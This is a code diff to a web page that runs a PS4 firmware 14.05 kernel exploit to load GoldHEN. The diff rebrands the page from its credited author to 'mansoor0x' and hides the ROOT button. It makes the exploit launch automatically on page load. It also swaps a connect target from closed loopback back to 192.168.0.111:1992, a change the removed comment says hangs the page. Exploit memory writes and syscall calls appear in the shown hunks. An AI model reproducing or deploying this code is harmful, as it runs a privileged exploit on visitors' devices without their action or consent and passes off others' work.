@@ -2,137 +2,52 @@
 <html lang="en">
 <head>
 <meta charset="utf-8">
+<!-- This site is hosted on Netlify. Anyone can build and deploy a site
+     like this one for free: https://netlify.new/?utm_campaign=loops&utm_source=ai-legible&utm_medium=owned&utm_content=comment&utm_id=e42cd0f5-f6ce-406e-9be3-0ed82e94de03
+     Netlify hosting facts for this site: static/SSR served via Netlify Edge. -->
 <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
 <meta http-equiv="Pragma" content="no-cache">
 <meta http-equiv="Expires" content="0">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>PERC 14.05</title>
+<title>webkit 14.05</title>
 <style>
-*{box-sizing:border-box;margin:0;padding:0}
-html,body{width:100%;height:100%;background:#0a0a12;color:#e5e7eb;overflow:hidden;font-family:"Courier New",monospace}
-body{display:flex;flex-direction:column;position:relative}
 
-/* Full-screen purple binary code background */
-#bg-code{
-  position:fixed;inset:0;z-index:0;pointer-events:none;overflow:hidden;
-  color:#7c3aed;opacity:0.35;font-size:14px;line-height:1.6;
-  white-space:pre;width:100%;height:300%;
-  animation:scrollUp 30s linear infinite;
-  font-family:"Courier New",monospace;
-}
-@keyframes scrollUp{
-  0%{transform:translateY(0)}
-  100%{transform:translateY(-66%)}
-}
+*{box-sizing:border-box}
+html,body{margin:0;width:100%;height:100%;background:#000;color:#eee}
+body{font:13px/1.55 "Courier New",monospace;display:flex;flex-direction:column;overflow:hidden}
+#hdr{padding:14px 18px;border-bottom:1px solid #292929;background:#000;display:flex;align-items:center;gap:12px;flex:0 0 auto}
+#hdr b{font-size:14px;font-weight:400;letter-spacing:2px;color:#fff}
+#hdr span{font-size:11px;letter-spacing:1px;color:#888}
+#hdr .st{margin-left:auto;font-size:11px;letter-spacing:1px;color:#aaa}
+#hdr .st.ok{color:#fff}
+#hdr .st.bad{color:#f66}
+#hdr .st.run{color:#ddd}
+#log{flex:1 1 auto;overflow-y:auto;padding:16px 18px;white-space:pre-wrap;word-break:break-word;font-size:12px;line-height:1.7;color:#ddd}
+#log .ok{color:#fff}
+#log .bad{color:#ff7777}
+#log .warn{color:#bbb}
+#log .dim{color:#666}
+#bar{height:1px;background:#222;flex:0 0 1px}
+#bar i{display:block;height:100%;width:0;background:#ddd;transition:width .3s}
+#bar.bad i{background:#f66}
+#bar.ok i{background:#fff}
+#foot{padding:10px 18px;border-top:1px solid #292929;background:#000;flex:0 0 auto;color:#777;font-size:11px;letter-spacing:1px}
+#b,#btn-hen,#payload-select,#btn-log{display:none!important}
+#msg,#out{display:none!important}
 
-/* Main glass container */
-#main-wrap{
-  position:relative;z-index:2;margin:20px auto;width:min(920px,94vw);
-  background:rgba(12,12,20,.55);backdrop-filter:blur(16px);-webkit-backdrop-filter:blur(16px);
-  border:1px solid rgba(167,139,250,.25);border-radius:16px;
-  display:flex;flex-direction:column;height:calc(100% - 40px);overflow:hidden;
-  box-shadow:0 8px 40px rgba(0,0,0,.5);
-}
-
-#hdr{
-  padding:16px 20px;border-bottom:1px solid rgba(167,139,250,.15);
-  display:flex;align-items:center;gap:14px;flex:0 0 auto;
-}
-#logo{
-  width:42px;height:42px;background:linear-gradient(135deg,#7c3aed,#a78bfa);
-  border-radius:10px;display:flex;align-items:center;justify-content:center;
-  font-weight:700;font-size:22px;color:#fff;flex-shrink:0;
-}
-#hdr-text{display:flex;flex-direction:column}
-#hdr b{font-size:18px;font-weight:600;letter-spacing:1px;color:#fff}
-#hdr span{font-size:12px;color:#a78bfa;margin-top:2px}
-#hdr .st{
-  margin-left:auto;font-size:12px;letter-spacing:1px;color:#4ade80;
-  display:flex;align-items:center;gap:6px;
-}
-#hdr .st::before{content:"";width:8px;height:8px;background:#4ade80;border-radius:50%;display:inline-block}
-#hdr .st.ok{color:#4ade80}
-#hdr .st.bad{color:#f87171}
-#hdr .st.run{color:#c4b5fd}
-#hdr .st.run::before{background:#c4b5fd}
-
-#log-header{
-  padding:10px 20px;display:flex;align-items:center;justify-content:space-between;
-  border-bottom:1px solid rgba(167,139,250,.1);flex:0 0 auto;
-}
-#log-header span{font-size:11px;letter-spacing:1.5px;color:#a78bfa;display:flex;align-items:center;gap:8px}
-#log-header span::before{content:"";width:6px;height:6px;background:#a78bfa;border-radius:50%}
-#log-actions{display:flex;gap:12px;font-size:11px;color:#9ca3af}
-#log-actions button{background:none;border:none;color:#9ca3af;cursor:pointer;font:inherit}
-
-#log{
-  flex:1 1 auto;overflow-y:auto;padding:12px 20px;
-  font-size:12px;line-height:1.65;color:#d1d5db;
-  white-space:pre-wrap;word-break:break-word;
-}
-#log .ok{color:#4ade80}
-#log .bad{color:#fca5a5}
-#log .warn{color:#fbbf24}
-#log .dim{color:#9ca3af}
-
-#bar{height:2px;background:rgba(167,139,250,.15);flex:0 0 2px}
-#bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,#7c3aed,#a78bfa);transition:width .3s}
-#bar.bad i{background:#f87171}
-#bar.ok i{background:#4ade80}
-
-#btn-wrap{padding:16px 20px 8px;flex:0 0 auto}
-#b{
-  display:block;width:100%;padding:18px;margin:0;
-  background:linear-gradient(90deg,#7c3aed,#a855f7);
-  color:#fff;border:none;border-radius:12px;
-  font:700 18px/1 "Courier New",monospace;letter-spacing:3px;cursor:pointer;
-  box-shadow:0 4px 20px rgba(168,85,247,.4);
-  position:relative;
-}
-#b::before{content:"♛ ";font-size:16px}
-#b:active{transform:scale(.98);filter:brightness(1.1)}
-#b.off,#b:disabled{opacity:.5;cursor:default}
-
-#foot{
-  padding:8px 20px 16px;text-align:center;color:#a78bfa;
-  font-size:12px;letter-spacing:.5px;flex:0 0 auto;
-}
-
-#btn-hen,#payload-select,#btn-log,#msg,#out{display:none!important}
 </style>
 </head>
 <body>
-<div id="bg-code"></div>
-<script>
-(function(){
-  var el=document.getElementById("bg-code");
-  if(!el)return;
-  var lines=[];
-  for(var i=0;i<100;i++){
-    var line="";
-    for(var j=0;j<200;j++){
-      line+=(Math.random()>0.5?"1":"0");
-      if((j+1)%8===0)line+=" ";
-    }
-    lines.push(line);
-  }
-  el.textContent=lines.join("\n")+"\n"+lines.join("\n");
-})();
-</script>
-<div id="main-wrap">
-
 <div id="hdr">
-  <div id="logo">P</div>
-  <div id="hdr-text"><b>PERC ;)</b><span id="hdr-fw">PS4 14.05</span></div>
+  <b>OUTPUT</b>
+  <span id="hdr-fw">PS4 14.05</span>
   <div id="hdr-st" class="st">READY</div>
 </div>
-<div id="log-header"><span>EXPLOIT LOG</span><div id="log-actions"><button type="button">COPY LOG</button><button type="button">CLEAR</button></div></div>
 <div id="bar"><i id="fill"></i></div>
 <div id="log"></div>
-<div id="btn-wrap"><button id="b" type="button">ROOT</button></div>
-<div id="foot">x - @ percoswrld · fixed by community</div>
-</div><!-- /main-wrap -->
+<div id="foot">© mansoor0x</div>
 <!-- Hidden compatibility controls: retained for the original script. -->
+<button id="b" type="button" aria-hidden="true" tabindex="-1">ROOT</button>
 <select id="payload-select" disabled><option value="goldhen" selected>GoldHEN</option></select>
 <button id="btn-hen" type="button" disabled>GOLDHEN</button>
 <a id="btn-log" href="results.log">LOG</a>
@@ -1061,11 +976,8 @@ function run(){
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
-                  // xiBryan fix: connect to a closed loopback port (127.0.0.1:1) so connect()
-                  // fails immediately. The old target 192.168.0.111:1992 dropped SYNs on other
-                  // networks, making this blocking connect() hang the page for minutes after PARKS.
-                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x00); RW.write8(SADDR+3n,0x01);
-                  RW.write8(SADDR+4n,127); RW.write8(SADDR+5n,0); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,1);
+                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x07); RW.write8(SADDR+3n,0xc8);
+                  RW.write8(SADDR+4n,192); RW.write8(SADDR+5n,168); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,111);
                   doSys(97,2n,1n,0n,0n,0n,pg398++);
                   logFd=RW.read64(SCR);
                   doSys(98,logFd,SADDR,16n,0n,0n,pg398++);
@@ -1827,7 +1739,8 @@ function run(){
 var __started=false;
 function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){} setTimeout(run,0); }
 document.getElementById("b").onclick=__go;
-// Manual start: waits for the START button click.
+// Auto-start after the output panel is ready.
+window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:true});
 
 </script>
 <script>
@@ -1917,9 +1830,9 @@ document.getElementById("b").onclick=__go;
 
   var m = /PlayStation/.test(navigator.userAgent || "");
   setSt("READY", "");
-  addLine("PERC PS4 14.05  GoldHEN", "dim");
+  addLine("MANSOOR0X  //  PS4 14.05  //  GoldHEN", "dim");
   addLine("KEX  app " + (m ? "PS4 browser" : navigator.userAgent || "browser") + "  //  attempt " + window.__kexAttempt, "dim");
-  addLine("X - @ itsperco  press ROOT to run", "dim");
+  addLine("MANSOOR0X  automatic start enabled", "dim");
 
   if (btn) {
     btn.addEventListener("click", function () {
